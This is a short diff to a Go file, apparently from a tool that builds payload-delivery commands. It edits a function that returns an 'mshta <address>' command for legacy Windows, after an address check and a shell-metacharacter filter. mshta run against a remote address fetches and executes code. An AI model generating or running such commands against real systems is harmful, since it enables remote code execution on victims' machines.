@@ -1543,7 +1543,7 @@ func buildScriptAddressHTACommand(address string, allowHTTP bool) string {
 	if effective == "" || !ScriptHTAAddressAllowed(effective, allowHTTP) || strings.ContainsAny(effective, " '\"`;$`\\\t\r\n?#") {
 		return ""
 	}
-	return "mshta " + strings.TrimRight(effective, "/") + ScriptHTAPayloadSuffix
+	return "mshta " + strings.TrimRight(effective, "/")
 }
 
 // BuildScriptHTACommand builds the Win7/legacy Windows mshta command for
